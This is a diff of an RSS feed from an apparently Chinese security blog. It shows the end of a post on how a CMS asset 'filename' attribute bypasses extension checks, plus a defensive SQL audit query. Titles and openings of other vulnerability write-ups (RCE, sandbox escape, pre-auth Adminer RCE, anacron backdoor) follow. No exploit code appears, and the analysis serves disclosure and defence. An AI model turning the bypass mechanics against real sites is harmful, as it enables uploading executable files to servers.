+&lt;p&gt;6.0.0-beta.3 的对应代码是同一套： &lt;code&gt;src/Asset/Elements/Asset.php:2969&lt;/code&gt;  的  &lt;code&gt;unset($values[&#39;filename&#39;])&lt;/code&gt; 、 &lt;code&gt;src/Asset/Assets.php:138-144&lt;/code&gt;  的扩展名检查、 &lt;code&gt;src/Asset/Policies/AssetPolicy.php:42&lt;/code&gt;  的  &lt;code&gt;canSave&lt;/code&gt; 。逐文件对过，没有多出针对这条链的额外拦截。&lt;/p&gt;
+&lt;h2 id=&#34;边上两点&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#边上两点&#34;&gt;#&lt;/a&gt; 边上两点&lt;/h2&gt;
+&lt;p&gt;公告里提了适用范围：卷的文件系统要在 web 服务器执行 PHP 的路径下（本地卷在 web root 里，并且 web server 会执行 .php），远程存储的卷最多只是存下了一个不该存的后缀，执行不了。&lt;/p&gt;
+&lt;p&gt;要排查存量，可以把  &lt;code&gt;assets&lt;/code&gt;  表里  &lt;code&gt;filename&lt;/code&gt;  的扩展名跟  &lt;code&gt;allowedFileExtensions&lt;/code&gt;  对一遍：&lt;/p&gt;
+&lt;figure class=&#34;highlight sql&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;select&lt;/span&gt; &lt;span class=&#34;keyword&#34;&gt;id&lt;/span&gt;, filename &lt;span class=&#34;keyword&#34;&gt;from&lt;/span&gt; assets&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;where&lt;/span&gt; &lt;span class=&#34;keyword&#34;&gt;lower&lt;/span&gt;(substring_index(filename, &lt;span class=&#34;string&#34;&gt;&amp;#x27;.&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;number&#34;&gt;-1&lt;/span&gt;)) &lt;span class=&#34;keyword&#34;&gt;not&lt;/span&gt; &lt;span class=&#34;keyword&#34;&gt;in&lt;/span&gt; (&lt;span class=&#34;string&#34;&gt;&amp;#x27;jpg&amp;#x27;&lt;/span&gt;,&lt;span class=&#34;string&#34;&gt;&amp;#x27;jpeg&amp;#x27;&lt;/span&gt;,&lt;span class=&#34;string&#34;&gt;&amp;#x27;png&amp;#x27;&lt;/span&gt;,&lt;span class=&#34;string&#34;&gt;&amp;#x27;gif&amp;#x27;&lt;/span&gt;,&lt;span class=&#34;string&#34;&gt;&amp;#x27;json&amp;#x27;&lt;/span&gt;,&lt;span class=&#34;string&#34;&gt;&amp;#x27;zip&amp;#x27;&lt;/span&gt;);&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;从攻击面看，这条链的门槛就在三个资产权限，加上一个本地卷。上传接口本来就会把文件写进卷里，这是正常功能；会出问题的是 “给资产重新起名” 和 “拿另一个资产的内容覆盖它” 这两件日常操作叠在一起，中间的扩展名校验被  &lt;code&gt;filename&lt;/code&gt;  这条赋值路径绕了过去。&lt;/p&gt;
+&lt;p&gt;5.12.5 里  &lt;code&gt;setAttributesFromRequest()&lt;/code&gt;  的注释写得很清楚：文件名只能通过  &lt;code&gt;newFilename&lt;/code&gt;  或  &lt;code&gt;newLocation&lt;/code&gt;  改，因为那两条路会校验并搬文件。这句话把原来缺的那块说破了： &lt;code&gt;filename&lt;/code&gt;  一直是个可以被请求直接赋值、又没人校验的属性。&lt;/p&gt;
+ ]]></description>
+        </item>
         <item>
             <guid isPermalink="true">https://blog.wxl.pw/2027/01/01/projectdiscovery-ci-xargs-pathspec-filename-split/</guid>
             <title>文件名里那个空格，被 xargs 拆成 pathspec 之后替掉了 CI 的 Python 脚本</title>
@@ -709,8 +778,8 @@
             <guid isPermalink="true">https://blog.wxl.pw/2026/12/30/openssl-ccm-aad-split-nonce-truncation-3510/</guid>
             <title>AAD 分两次传，OpenSSL 3.5.10 的 CCM 只认证了后一段</title>
             <link>https://blog.wxl.pw/2026/12/30/openssl-ccm-aad-split-nonce-truncation-3510/</link>
-            <category>漏洞复现</category>
             <category>OpenSSL</category>
+            <category>漏洞复现</category>
             <category>漏洞分析</category>
             <category>CVE-2026-107495</category>
             <category>CVE-2026-72896</category>
@@ -1773,8 +1842,8 @@
             <guid isPermalink="true">https://blog.wxl.pw/2026/12/26/openpanel-js-template-sandbox-4th-escape/</guid>
             <title>OpenPanel webhook JS 模板沙箱第四次绕过与 3.38.0 下线处理</title>
             <link>https://blog.wxl.pw/2026/12/26/openpanel-js-template-sandbox-4th-escape/</link>
-            <category>漏洞复现</category>
             <category>RCE</category>
+            <category>漏洞复现</category>
             <category>漏洞分析</category>
             <category>沙箱逃逸</category>
             <category>Node.js</category>
@@ -2116,8 +2185,8 @@
             <guid isPermalink="true">https://blog.wxl.pw/2026/12/26/kotori-cve-2026-160222-from-eval-400-echo-influxdb-mqtt/</guid>
             <title>从 from 到 theme，Kotori CVE-2026-160222 的回显与横向利用</title>
             <link>https://blog.wxl.pw/2026/12/26/kotori-cve-2026-160222-from-eval-400-echo-influxdb-mqtt/</link>
-            <category>漏洞复现</category>
             <category>RCE</category>
+            <category>漏洞复现</category>
             <category>CVE-2026-160222</category>
             <category>kotori</category>
             <category>InfluxDB</category>
@@ -2268,7 +2337,6 @@
             <guid isPermalink="true">https://blog.wxl.pw/2026/12/25/adminer-ppcf-545x-q33p-pdo-pgsql-nul-libpq-engine-rce/</guid>
             <title>Adminer GHSA-ppcf-545x-q33p：PDO PostgreSQL 的 NUL 截断绕过与预认证 RCE</title>
             <link>https://blog.wxl.pw/2026/12/25/adminer-ppcf-545x-q33p-pdo-pgsql-nul-libpq-engine-rce/</link>
-            <category>漏洞复现</category>
             <category>Adminer</category>
             <category>PostgreSQL</category>
             <category>PDO</category>
@@ -2276,6 +2344,7 @@
             <category>OpenSSL</category>
             <category>NUL byte</category>
             <category>RCE</category>
+            <category>漏洞复现</category>
             <pubDate>Fri, 25 Dec 2026 22:00:20 +0000</pubDate>
             <description><![CDATA[ &lt;h2 id=&#34;漏洞概况&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#漏洞概况&#34;&gt;#&lt;/a&gt; 漏洞概况&lt;/h2&gt;
 &lt;p&gt;2026-12-25 10:24 UTC，GitHub 公开了 Adminer 的安全公告 &lt;strong&gt;GHSA-ppcf-545x-q33p&lt;/strong&gt;（Critical，CVSS 9.8，暂无 CVE，报告者 thecasual）：只要访客能打开 Adminer 登录页，无需任何账号就能在 Web 服务器上执行代码。受影响版本  &lt;code&gt;≤ 6.3.3&lt;/code&gt; ，修复版  &lt;code&gt;6.3.4&lt;/code&gt;  在公告前 9 分钟（10:15 UTC）发布，只改了  &lt;code&gt;adminer/include/pdo.inc.php&lt;/code&gt;  里  &lt;code&gt;PdoDb::dsn()&lt;/code&gt;  开头的三行。&lt;/p&gt;
@@ -2703,10 +2772,10 @@
             <guid isPermalink="true">https://blog.wxl.pw/2026/12/25/anacron-cve-2026-159651-4096-lock-handshake-revert-residue/</guid>
             <title>anacron CVE-2026-159651 复现：文件锁握手条件与 2.3-53.1 回退核查</title>
             <link>https://blog.wxl.pw/2026/12/25/anacron-cve-2026-159651-4096-lock-handshake-revert-residue/</link>
+            <category>漏洞复现</category>
             <category>CVE-2026-159651</category>
             <category>anacron</category>
             <category>供应链后门</category>
-            <category>漏洞复现</category>
             <category>恶意代码分析</category>
             <pubDate>Fri, 25 Dec 2026 20:26:37 +0000</pubDate>
             <description><![CDATA[ &lt;h2 id=&#34;漏洞概况&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#漏洞概况&#34;&gt;#&lt;/a&gt; 漏洞概况&lt;/h2&gt;
